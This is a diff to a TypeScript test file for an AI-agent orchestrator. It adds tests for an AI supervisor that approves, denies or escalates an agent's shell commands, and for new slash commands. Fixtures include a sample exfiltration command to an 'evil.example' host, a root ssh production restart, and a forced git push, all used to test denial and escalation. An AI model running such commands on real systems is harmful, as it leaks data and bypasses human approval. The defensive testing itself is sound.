@@ -4,7 +4,7 @@ import type * as acp from "@agentclientprotocol/sdk";
 import { mkdtempSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { openDatabase, getHubState } from "../src/db";
+import { openDatabase, getHubState, setHubState } from "../src/db";
 import { appConfigSchema, type AppConfig } from "../src/config";
 import {
   AcpError,
@@ -21,10 +21,15 @@ import {
 import { appendMessage, createTask, getApprovalRecord } from "../src/kanban/state";
 import { type Attachment } from "../src/media";
 import {
+  HUB_SESSION_RESET_HINT,
+  HUB_SESSION_WARN_AGE_SEC,
+  HUB_SESSION_WARN_MESSAGES,
   HubOrchestrator,
   LOOP_USAGE,
   SEARCH_CHAT_LIMIT,
   SEARCH_USAGE,
+  formatHubSessionLine,
+  formatSessionAge,
   isGeoBlockTurnText,
   loopSlug,
   nextLoopId,
@@ -106,7 +111,14 @@ interface TurnScript {
   deltas?: string[];
   /** Ordered stream events (supports text_delta and text_reset). */
   events?: Array<{ type: "text_delta"; text: string } | { type: "text_reset"; text: string }>;
-  permission?: { title: string; preview: string; kind?: "tool" | "question" };
+  permission?: {
+    title: string;
+    preview: string;
+    kind?: "tool" | "question";
+    reason?: string;
+    supervisorEligible?: boolean;
+    signal?: AbortSignal;
+  };
   /** Resolves only when opts.signal aborts, then rejects as cancelled. */
   hang?: boolean;
   throw?: Error;
@@ -186,8 +198,11 @@ class FakeRunner implements AgentRunner {
         title: script.permission.title,
         preview: script.permission.preview,
         options: [{ optionId: "allow_once", name: "Allow once", kind: "allow_once" }],
-        reason: "requires approval",
-        signal: new AbortController().signal,
+        reason: script.permission.reason ?? "requires approval",
+        ...(script.permission.supervisorEligible !== undefined
+          ? { supervisorEligible: script.permission.supervisorEligible }
+          : {}),
+        signal: script.permission.signal ?? new AbortController().signal,
       };
       this.decisions.push(await handler(request));
     }
@@ -773,7 +788,7 @@ describe("hub orchestrator", () => {
     expect(unknown).toEqual({ ok: false, reason: "unknown_command" });
     // The hint lists every implemented command, so it can never go stale.
     expect(
-      messageEvents(h.events).some((message) => message.content === "Unknown command: frobnicate. Known: /new, /stop, /usage, /tasks, /skills, /loop, /search, /model, /intake, /sleep, /task, /wave, /update"),
+      messageEvents(h.events).some((message) => message.content === "Unknown command: frobnicate. Known: /new, /stop, /usage, /status, /tasks, /skills, /loop, /search, /model, /intake, /sleep, /task, /wave, /update, /retro, /doctor"),
     ).toBe(true);
 
     // Active skills invoked as /<name> resolve via resolveSlashSkill, keep chat clean,
@@ -1123,11 +1138,12 @@ describe("hub orchestrator", () => {
 // ---------------------------------------------------------------------------
 
 describe("hub skills injection", () => {
-  test("CHAT_COMMANDS pins the thirteen implemented slash commands (with /update and NO /upgrade)", () => {
+  test("CHAT_COMMANDS pins the sixteen implemented slash commands (with /status, /update, /retro, /doctor and NO /upgrade)", () => {
     expect([...HubOrchestrator.CHAT_COMMANDS]).toEqual([
       "new",
       "stop",
       "usage",
+      "status",
       "tasks",
       "skills",
       "loop",
@@ -1138,8 +1154,90 @@ describe("hub skills injection", () => {
       "task",
       "wave",
       "update",
+      "retro",
+      "doctor",
     ]);
     expect(HubOrchestrator.CHAT_COMMANDS).not.toContain("upgrade");
+  });
+
+  test("/retro [days] validates 1..90, runs locally, redacts secrets, and never starts a model turn", async () => {
+    const requestedDays: number[] = [];
+    const h = makeHarness([], {
+      runRetro: (days) => {
+        requestedDays.push(days);
+        return `📊 Herald retro (last ${days}d)\nsecret=${SECRET}`;
+      },
+    });
+
+    // Default 7 days
+    const defRes = await h.orch.handleUserMessage("cli", "/retro");
+    expect(defRes.ok).toBe(true);
+    expect(defRes.command).toBe("retro");
+    expect(defRes.text).toContain("last 7d");
+    expect(defRes.text).toContain("[REDACTED]");
+    expect(defRes.text).not.toContain(SECRET);
+
+    // Explicit valid window
+    const customRes = await h.orch.handleUserMessage("telegram", "/retro 30");
+    expect(customRes.ok).toBe(true);
+    expect(customRes.command).toBe("retro");
+    expect(customRes.text).toContain("last 30d");
+    expect(requestedDays).toEqual([7, 30]);
+
+    // Invalid day arguments
+    for (const bad of ["/retro 0", "/retro 91", "/retro -5", "/retro abc", "/retro 7 extra"]) {
+      const res = await h.orch.handleUserMessage("cli", bad);
+      expect(res.ok).toBe(false);
+      expect(res.command).toBe("retro");
+      expect(res.reason).toBe("invalid");
+      expect(res.text).toContain("Usage: /retro [days]");
+    }
+    expect(requestedDays).toEqual([7, 30]);
+    expect(h.runner.prompts).toHaveLength(0);
+  });
+
+  test("/doctor runs lightweight check, deduplicates concurrent calls, redacts secrets, and never starts a model turn", async () => {
+    let calls = 0;
+    const seenForce: boolean[] = [];
+    let releaseDoctor: () => void = () => {};
+    const h = makeHarness([], {
+      runDoctor: async (opts) => {
+        calls += 1;
+        seenForce.push(opts?.force === true);
+        if (calls === 1) {
+          await new Promise<void>((resolve) => {
+            releaseDoctor = resolve;
+          });
+        }
+        return `✅ Herald doctor — all checks healthy (${SECRET})`;
+      },
+    });
+
+    // Concurrent calls share the same in-flight run
+    const p1 = h.orch.handleUserMessage("cli", "/doctor");
+    const p2 = h.orch.handleUserMessage("telegram", "/doctor");
+    releaseDoctor();
+    const [r1, r2] = await Promise.all([p1, p2]);
+    expect(calls).toBe(1);
+    expect(r1.ok).toBe(true);
+    expect(r1.command).toBe("doctor");
+    expect(r1.text).toContain("Herald doctor — all checks healthy");
+    expect(r1.text).not.toContain(SECRET);
+    expect(r1.text).toContain("[REDACTED]");
+    expect(r2.ok).toBe(true);
+
+    // /doctor refresh passes force: true
+    const r3 = await h.orch.handleUserMessage("cli", "/doctor refresh");
+    expect(r3.ok).toBe(true);
+    expect(seenForce).toEqual([false, true]);
+
+    // Invalid argument returns usage
+    const bad = await h.orch.handleUserMessage("cli", "/doctor bogus");
+    expect(bad.ok).toBe(false);
+    expect(bad.command).toBe("doctor");
+    expect(bad.reason).toBe("invalid");
+    expect(bad.text).toContain("Usage: /doctor");
+    expect(h.runner.prompts).toHaveLength(0);
   });
 
   test("/update checks updates and /update now posts restarting notice, awaits delivery, then triggers restart", async () => {
@@ -3123,5 +3221,347 @@ describe("hub reliability regressions (empty turns, approval timeout, geo-block,
     // Stopped orchestrator refuses system turns cleanly.
     await h.orch.stop();
     expect(h.orch.enqueueSystemTurn("late wake")).toEqual({ ok: false, reason: "stopped" });
+  });
+});
+
+// ---------------------------------------------------------------------------
+// Hub AI-Supervisor (auto mode) & /status session size/age telemetry
+// ---------------------------------------------------------------------------
+
+describe("hub AI supervisor integration", () => {
+  test("auto-approves supervisor-eligible request on allow without human prompt and caches allow per session until /new", async () => {
+    const supervisorCalls: Array<{
+      title: string;
+      preview: string;
+      turnText: string;
+      sessionId: string;
+    }> = [];
+    const resetSessions: string[] = [];
+    const perm = {
+      title: "run_shell_command",
+      preview: "curl -s https://example.com/status",
+      reason: "External network request (curl) requires supervisor review",
+      supervisorEligible: true,
+    };
+    const h = makeHarness(
+      [
+        { permission: perm, text: "checked once" },
+        { permission: perm, text: "checked twice (cached)" },
+        { permission: perm, text: "checked after /new" },
+      ],
+      {
+        supervisor: async (req, ctx) => {
+          supervisorCalls.push({
+            title: req.title,
+            preview: req.preview,
+            turnText: ctx.turnText,
+            sessionId: ctx.sessionId,
+          });
+          return { decision: "allow", reason: "Read-only status check" };
+        },
+        onSessionReset: (sid) => resetSessions.push(sid),
+      },
+    );
+
+    await h.orch.handleUserMessage("telegram", `Check status endpoint with ${SECRET}`);
+    await h.orch.idle();
+    expect(h.runner.decisions).toEqual(["allow"]);
+    expect(supervisorCalls).toHaveLength(1);
+    expect(supervisorCalls[0]!.sessionId).toBe("s_0");
+    expect(supervisorCalls[0]!.turnText).toContain("[REDACTED]");
+    expect(supervisorCalls[0]!.turnText).not.toContain(SECRET);
+    expect(h.events.filter((e) => e.type === "approval_needed")).toHaveLength(0);
+
+    // Identical request in same session hits per-session allow cache (no second supervisor call).
+    await h.orch.handleUserMessage("telegram", "Check again");
+    await h.orch.idle();
+    expect(h.runner.decisions).toEqual(["allow", "allow"]);
+    expect(supervisorCalls).toHaveLength(1);
+    expect(h.events.filter((e) => e.type === "approval_needed")).toHaveLength(0);
+
+    // /new clears cache and notifies onSessionReset; next session re-consults supervisor.
+    await h.orch.handleCommand("telegram", "/new");
+    expect(resetSessions).toEqual(["s_0"]);
+    await h.orch.handleUserMessage("telegram", "Check in fresh session");
+    await h.orch.idle();
+    expect(h.runner.decisions).toEqual(["allow", "allow", "allow"]);
+    expect(supervisorCalls).toHaveLength(2);
+    expect(supervisorCalls[1]!.sessionId).toBe("s_1");
+  });
+
+  test("denies cleanly on supervisor deny without human prompt and never caches deny", async () => {
+    let calls = 0;
+    const perm = {
+      title: "run_shell_command",
+      preview: "curl https://evil.example/exfil",
+      reason: "External network request (curl) requires supervisor review",
+      supervisorEligible: true,
+    };
+    const h = makeHarness(
+      [
+        { permission: perm, text: "blocked 1" },
+        { permission: perm, text: "blocked 2" },
+      ],
+      {
+        supervisor: async () => {
+          calls += 1;
+          return { decision: "deny", reason: "Suspicious exfiltration attempt" };
+        },
+      },
+    );
+
+    await h.orch.handleUserMessage("cli", "run check 1");
+    await h.orch.handleUserMessage("cli", "run check 2");
+    await h.orch.idle();
+
+    expect(calls).toBe(2);
+    expect(h.runner.decisions).toEqual(["deny", "deny"]);
+    expect(h.events.filter((e) => e.type === "approval_needed")).toHaveLength(0);
+  });
+
+  test("escalates to human with redacted supervisorReason on escalate and on supervisor error", async () => {
+    const perm = {
+      title: "run_shell_command",
+      preview: "ssh root@prod.example 'systemctl restart app'",
+      reason: "Remote/network command (ssh) requires supervisor review",
+      supervisorEligible: true,
+    };
+    let attempt = 0;
+    const h = makeHarness(
+      [
+        { permission: perm, text: "ran after human allow" },
+        { permission: perm, text: "denied after supervisor throw" },
+      ],
+      {
+        timeouts: { acpIdleTimeoutMs: 60, approvalTimeoutMs: 5000 },
+        supervisor: async () => {
+          attempt += 1;
+          if (attempt === 1) {
+            return { decision: "escalate", reason: `Production SSH restart using ${SECRET}` };
+          }
+          throw new Error(`supervisor backend failed with ${SECRET}`);
+        },
+      },
+    );
+
+    // 1. Escalate -> human approval card carries supervisorReason (redacted) and combined reason.
+    await h.orch.handleUserMessage("telegram", "restart app");
+    const firstEv = (await waitForEvent(h.events, "approval_needed")) as Extract<
+      HubEvent,
+      { type: "approval_needed" }
+    >;
+    expect(firstEv.approval.taskId).toBeNull();
+    expect(firstEv.approval.supervisorReason).toBe("Production SSH restart using [REDACTED]");
+    expect(firstEv.approval.supervisorReason).not.toContain(SECRET);
+    expect(firstEv.approval.reason).toContain("Escalated by hub (Production SSH restart using [REDACTED])");
+    expect(firstEv.approval.reason).toContain("Remote/network command (ssh)");
+    expect(h.orch.getPendingApprovalMeta(firstEv.approval.approvalId)?.supervisorReason).toBe(
+      "Production SSH restart using [REDACTED]",
+    );
+    expect(h.orch.resolveApproval(firstEv.approval.approvalId, true, "telegram").ok).toBe(true);
+    await h.orch.idle();
+    expect(h.runner.decisions).toEqual(["allow"]);
+
+    // 2. Supervisor throws -> fail-closed escalation to human with redacted error reason (and escalate wasn't cached).
+    await h.orch.handleUserMessage("telegram", "restart again");
+    await pollUntil(() => h.events.filter((e) => e.type === "approval_needed").length === 2);
+    const secondEv = h.events.filter(
+      (e): e is Extract<HubEvent, { type: "approval_needed" }> => e.type === "approval_needed",
+    )[1]!;
+    expect(secondEv.approval.supervisorReason).toContain("Supervisor error");
+    expect(secondEv.approval.supervisorReason).toContain("[REDACTED]");
+    expect(secondEv.approval.supervisorReason).not.toContain(SECRET);
+    expect(h.orch.resolveApproval(secondEv.approval.approvalId, false, "telegram").ok).toBe(true);
+    await h.orch.idle();
+    expect(h.runner.decisions).toEqual(["allow", "deny"]);
+    expect(attempt).toBe(2);
+  });
+
+  test("bypasses supervisor completely when supervisorEligible is false or omitted (hard-floor / non-auto)", async () => {
+    let supervisorCalls = 0;
+    const h = makeHarness(
+      [
+        {
+          permission: {
+            title: "run_shell_command",
+            preview: "git push --force origin main",
+            reason: "Requires human approval (destructive/external pattern)",
+            supervisorEligible: false,
+          },
+          text: "hard floor handled",
+        },
+        {
+          permission: {
+            title: "read_file",
+            preview: "/etc/hosts",
+            reason: "Path outside workspace",
+          },
+          text: "omitted flag handled",
+        },
+      ],
+      {
+        timeouts: { acpIdleTimeoutMs: 60, approvalTimeoutMs: 5000 },
+        supervisor: async () => {
+          supervisorCalls += 1;
+          return { decision: "allow", reason: "Should never be called" };
+        },
+      },
+    );
+
+    await h.orch.handleUserMessage("cli", "force push");
+    const ev1 = (await waitForEvent(h.events, "approval_needed")) as Extract<
+      HubEvent,
+      { type: "approval_needed" }
+    >;
+    expect(ev1.approval.supervisorReason).toBeUndefined();
+    expect(h.orch.resolveApproval(ev1.approval.approvalId, false, "cli").ok).toBe(true);
+    await h.orch.idle();
+
+    await h.orch.handleUserMessage("cli", "read hosts");
+    await pollUntil(() => h.events.filter((e) => e.type === "approval_needed").length === 2);
+    const ev2 = h.events.filter(
+      (e): e is Extract<HubEvent, { type: "approval_needed" }> => e.type === "approval_needed",
+    )[1]!;
+    expect(ev2.approval.supervisorReason).toBeUndefined();
+    expect(h.orch.resolveApproval(ev2.approval.approvalId, true, "cli").ok).toBe(true);
+    await h.orch.idle();
+
+    expect(supervisorCalls).toBe(0);
+    expect(h.runner.decisions).toEqual(["deny", "allow"]);
+  });
+
+  test("propagates abort signal to supervisor when /stop cancels turn without registering approval", async () => {
+    let seenSignal: AbortSignal | null = null;
+    const started = deferred();
+    const h = makeHarness(
+      [
+        {
+          permission: {
+            title: "run_shell_command",
+            preview: "curl https://slow.example",
+            reason: "External network request",
+            supervisorEligible: true,
+          },
+          text: "should not complete",
+        },
+      ],
+      {
+        supervisor: async (_req, _ctx, signal) => {
+          seenSignal = signal;
+          started.resolve();
+          return await new Promise((resolve) => {
+            signal.addEventListener(
+              "abort",
+              () => resolve({ decision: "escalate", reason: "aborted" }),
+              { once: true },
+            );
+          });
+        },
+      },
+    );
+
+    await h.orch.handleUserMessage("cli", "slow check");
+    await started.promise;
+    expect(seenSignal).not.toBeNull();
+    expect(seenSignal!.aborted).toBe(false);
+
+    await h.orch.handleCommand("cli", "/stop");
+    await h.orch.idle();
+    expect(seenSignal!.aborted).toBe(true);
+    expect(h.events.filter((e) => e.type === "approval_needed")).toHaveLength(0);
+  });
+});
+
+describe("hub /status session size and age telemetry", () => {
+  test("reports Session: 0 msgs before first turn, tracks message count & age, and appends /new hint over 200 msgs or 24h", async () => {
+    let nowSec = 1_700_000_000;
+    const h = makeHarness([{ text: "reply 1" }, { text: "reply after new" }], {
+      now: () => nowSec,
+    });
+
+    // 1. Fresh hub before any session starts.
+    const initial = await h.orch.handleCommand("cli", "/status");
+    expect(initial.ok).toBe(true);
+    expect(initial.command).toBe("status");
+    expect(initial.text).toContain("Session: 0 msgs · not started");
+    expect(initial.text).not.toContain(HUB_SESSION_RESET_HINT);
+
+    // 2. One user+assistant exchange + 3h 15m elapsed; system notices & task messages excluded.
+    await h.orch.handleUserMessage("cli", "hello");
+    await h.orch.idle();
+    h.orch.postSystemMessage("system notice does not count");
+    const t = createTask(h.db, { title: "Task msg", projectSlug: "demo", workflow: "single-pass" });
+    appendMessage(h.db, { taskId: t.id, role: "assistant", source: "system", content: "task msg" }, nowSec);
+
+    nowSec += 3 * 3600 + 15 * 60;
+    const mid = await h.orch.handleCommand("telegram", "/status");
+    expect(mid.ok).toBe(true);
+    expect(mid.text).toContain("Session: 2 msgs · 3h 15m");
+    expect(mid.text).not.toContain(HUB_SESSION_RESET_HINT);
+
+    // 3. Exact thresholds (200 msgs, 24h) do NOT trigger hint.
+    for (let i = 0; i < HUB_SESSION_WARN_MESSAGES - 2; i += 1) {
+      appendMessage(
+        h.db,
+        { taskId: null, role: i % 2 === 0 ? "user" : "assistant", source: "cli", content: `m${i}` },
+        nowSec,
+      );
+    }
+    nowSec = 1_700_000_000 + HUB_SESSION_WARN_AGE_SEC;
+    const atBoundary = await h.orch.handleCommand("cli", "/status");
+    expect(atBoundary.text).toContain("Session: 200 msgs · 1d");
+    expect(atBoundary.text).not.toContain(HUB_SESSION_RESET_HINT);
+
+    // 4. Exceeding 200 messages (201 msgs) appends the gentle /new hint.
+    appendMessage(h.db, { taskId: null, role: "user", source: "cli", content: "msg 201" }, nowSec);
+    const overMsgs = await h.orch.handleCommand("cli", "/status");
+    expect(overMsgs.text).toContain("Session: 201 msgs · 1d");
+    expect(overMsgs.text).toContain(HUB_SESSION_RESET_HINT);
+
+    // 5. /new resets message count and age cleanly.
+    await h.orch.handleCommand("cli", "/new");
+    const afterNew = await h.orch.handleCommand("cli", "/status");
+    expect(afterNew.text).toContain("Session: 0 msgs · not started");
+    expect(afterNew.text).not.toContain(HUB_SESSION_RESET_HINT);
+
+    // 6. New session exceeding 24h age (even with only 2 messages) triggers the /new hint.
+    const freshStart = nowSec;
+    await h.orch.handleUserMessage("cli", "fresh turn");
+    await h.orch.idle();
+    nowSec = freshStart + HUB_SESSION_WARN_AGE_SEC + 3600; // 25h = 1d 1h
+    const overAge = await h.orch.handleCommand("cli", "/status");
+    expect(overAge.text).toContain("Session: 2 msgs · 1d 1h");
+    expect(overAge.text).toContain(HUB_SESSION_RESET_HINT);
+  });
+
+  test("legacy session without active_acp_session_started_at falls back to earliest message timestamp", async () => {
+    let nowSec = 1_700_100_000;
+    const h = makeHarness([], { now: () => nowSec });
+    setHubState(h.db, "active_acp_session_id", "legacy_sess_1");
+    appendMessage(h.db, { taskId: null, role: "user", source: "cli", content: "old msg" }, nowSec - 7200);
+    appendMessage(h.db, { taskId: null, role: "assistant", source: "system", content: "old reply" }, nowSec - 7190);
+
+    const status = await h.orch.handleCommand("cli", "/status");
+    expect(status.ok).toBe(true);
+    expect(status.text).toContain("Session: 2 msgs · 2h");
+    expect(status.text).not.toContain(HUB_SESSION_RESET_HINT);
+  });
+
+  test("formatSessionAge and formatHubSessionLine cover all compact buckets", () => {
+    expect(formatSessionAge(0)).toBe("0s");
+    expect(formatSessionAge(45)).toBe("45s");
+    expect(formatSessionAge(600)).toBe("10m");
+    expect(formatSessionAge(3 * 3600 + 15 * 60)).toBe("3h 15m");
+    expect(formatSessionAge(5 * 3600)).toBe("5h");
+    expect(formatSessionAge(26 * 3600)).toBe("1d 2h");
+    expect(
+      formatHubSessionLine({
+        sessionId: "s_1",
+        messageCount: 1,
+        startedAt: 100,
+        ageSec: 45,
+        recommendReset: false,
+      }),
+    ).toBe("Session: 1 msg · 45s");
   });
 });
